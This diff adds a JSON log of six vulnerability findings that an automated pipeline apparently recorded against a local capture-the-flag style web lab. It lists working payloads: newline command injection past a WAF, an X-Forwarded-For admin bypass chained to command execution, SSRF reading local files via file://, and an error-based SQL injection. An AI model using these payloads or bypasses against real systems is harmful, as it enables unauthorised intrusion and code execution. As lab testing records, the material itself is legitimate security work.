@@ -1,0 +1,121 @@
+[
+  {
+    "id": "ARES-0001",
+    "discovered": "2026-04-11T00:00:00+00:00",
+    "target": "http://localhost:9090",
+    "target_type": "PHP/Apache",
+    "vuln_type": "cmdi",
+    "endpoint": "/ping.php",
+    "param": "host",
+    "payload": "8.8.8.8%0aid",
+    "bypass_technique": "newline injection (WAF strips ;|& but not %0a)",
+    "confirmation": "uid=33(www-data)",
+    "severity": "critical",
+    "rce": true,
+    "chain": [
+      "cmdi",
+      "RCE",
+      "flag read"
+    ],
+    "flag_captured": true,
+    "notes": "WAF blocks common separators (;|&) but newline (%0a) bypasses all filters. First confirmed zero-day on the hardened gauntlet."
+  },
+  {
+    "id": "ARES-0002",
+    "discovered": "2026-04-11T00:00:00+00:00",
+    "target": "http://localhost:9090",
+    "target_type": "PHP/Apache",
+    "vuln_type": "auth_bypass",
+    "endpoint": "/admin/",
+    "param": "",
+    "payload": "X-Forwarded-For: 127.0.0.1",
+    "bypass_technique": "IP spoofing via X-Forwarded-For header \u2014 server trusts proxy headers for auth",
+    "confirmation": "HTTP 200 on /admin/ (was 403)",
+    "severity": "critical",
+    "rce": false,
+    "chain": [
+      "auth_bypass",
+      "admin panel access"
+    ],
+    "flag_captured": false,
+    "notes": "Server checks X-Forwarded-For for admin IP whitelist. Setting it to 127.0.0.1 grants full admin access."
+  },
+  {
+    "id": "ARES-0003",
+    "discovered": "2026-04-11T00:00:00+00:00",
+    "target": "http://localhost:9090",
+    "target_type": "PHP/Apache",
+    "vuln_type": "cmdi",
+    "endpoint": "/admin/",
+    "param": "cmd",
+    "payload": "id (with X-Forwarded-For: 127.0.0.1 header)",
+    "bypass_technique": "Auth bypass + direct command execution via cmd parameter on admin panel",
+    "confirmation": "uid=33(www-data) gid=33(www-data)",
+    "severity": "critical",
+    "rce": true,
+    "chain": [
+      "auth_bypass",
+      "admin access",
+      "cmdi via cmd param",
+      "RCE"
+    ],
+    "flag_captured": true,
+    "notes": "Admin panel at /admin/ has a cmd parameter that executes system commands directly. Combined with ARES-0002 auth bypass for full RCE chain."
+  },
+  {
+    "id": "ARES-0004",
+    "discovered": "2026-04-11T00:00:00+00:00",
+    "target": "http://localhost:9090",
+    "target_type": "PHP/Apache",
+    "vuln_type": "ssrf",
+    "endpoint": "/api/data.php",
+    "param": "url",
+    "payload": "file:///etc/hostname",
+    "bypass_technique": "SSRF via file:// protocol \u2014 server-side fetch with no protocol restriction",
+    "confirmation": "Hostname string returned (short response, valid hostname)",
+    "severity": "high",
+    "rce": false,
+    "chain": [
+      "ssrf",
+      "local file read via file:// protocol"
+    ],
+    "flag_captured": false,
+    "notes": "The fetch endpoint at /api/data.php?action=fetch&url= accepts file:// URLs, allowing reading arbitrary local files through SSRF."
+  },
+  {
+    "id": "ARES-0005",
+    "discovered": "2026-04-11T00:00:00+00:00",
+    "target": "http://localhost:9090",
+    "target_type": "PHP/Apache",
+    "vuln_type": "direct_access",
+    "endpoint": "/flag.txt",
+    "param": "",
+    "payload": "GET /flag.txt HTTP/1.1",
+    "bypass_technique": "Direct file access \u2014 flag.txt in webroot with no access control",
+    "confirmation": "Flag content returned in response body",
+    "severity": "high",
+    "rce": false,
+    "chain": [
+      "direct access"
+    ],
+    "flag_captured": true,
+    "notes": "Flag file sitting in webroot with no authentication or access controls. Discovered via pathfinder hidden file scan."
+  },
+  {
+    "id": "ARES-0006",
+    "discovered": "2026-04-12T05:07:28.137472+00:00",
+    "target": "http://localhost:9090",
+    "target_type": "web",
+    "vuln_type": "sqli",
+    "endpoint": "/search.php",
+    "param": "q",
+    "payload": "' AND EXTRACTVALUE(1,CONCAT(0x7e,'ARES_5HJSF4P2HTWV'))--",
+    "bypass_technique": "ARES_5HJSF4P2HTWV",
+    "confirmation": "ARES_5HJSF4P2HTWV",
+    "severity": "high",
+    "rce": false,
+    "chain": [],
+    "flag_captured": false,
+    "notes": "Discovered by ARES pipeline on http://localhost:9090"
+  }
+]
